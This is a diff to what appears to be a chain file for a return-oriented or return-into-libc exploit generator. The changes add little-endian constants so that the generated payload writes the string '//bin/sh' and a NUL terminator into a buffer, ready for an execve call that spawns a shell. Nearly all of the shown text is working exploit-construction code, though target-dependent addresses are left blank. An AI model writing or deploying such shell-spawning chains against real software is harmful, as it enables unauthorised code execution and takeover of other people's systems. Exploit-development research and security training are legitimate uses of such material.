@@ -18,18 +18,20 @@
 ; frame above is appended to the payload directly after this chain. The only
 ; part expressible as chain steps is writing the path string into a buffer.
 
-; '//bin/sh' setup
-lc(REG1)         ; REG1 <- "/bin"
-lc(REG2)         ; REG2 <- &buf
-st(REG2, REG1)   ; [buf] <- "/bin"
-lc(REG1)         ; REG1 <- "//sh"
-lc(REG2)         ; REG2 <- &buf+4
-st(REG2, REG1)   ; [buf+4] <- "//sh"
+; '//bin/sh' setup. The lc() constants (second argument) are only used by
+; --output-payload; &buf is target-dependent, so those lc() are left blank
+; (payload shows <SET VALUE>).
+lc(REG1, 0x6e69622f)   ; REG1 <- "/bin"  (little-endian)
+lc(REG2)               ; REG2 <- &buf
+st(REG2, REG1)         ; [buf]   <- "/bin"
+lc(REG1, 0x68732f2f)   ; REG1 <- "//sh"  (little-endian)
+lc(REG2)               ; REG2 <- &buf+4
+st(REG2, REG1)         ; [buf+4] <- "//sh"
 
 ; NUL terminator
-lc(REG1)         ; REG1 <- 0
-lc(REG2)         ; REG2 <- &buf+8
-st(REG2, REG1)   ; [buf+8] <- 0
+lc(REG1, 0)            ; REG1 <- 0
+lc(REG2)               ; REG2 <- &buf+8
+st(REG2, REG1)         ; [buf+8] <- 0
 
 ; execve(&buf, NULL, NULL): see the return-into-libc call frame commented above
 ; raw([jmp], [eax], [], [eax]) ; jmp execve  (if you prefer a register-indirect
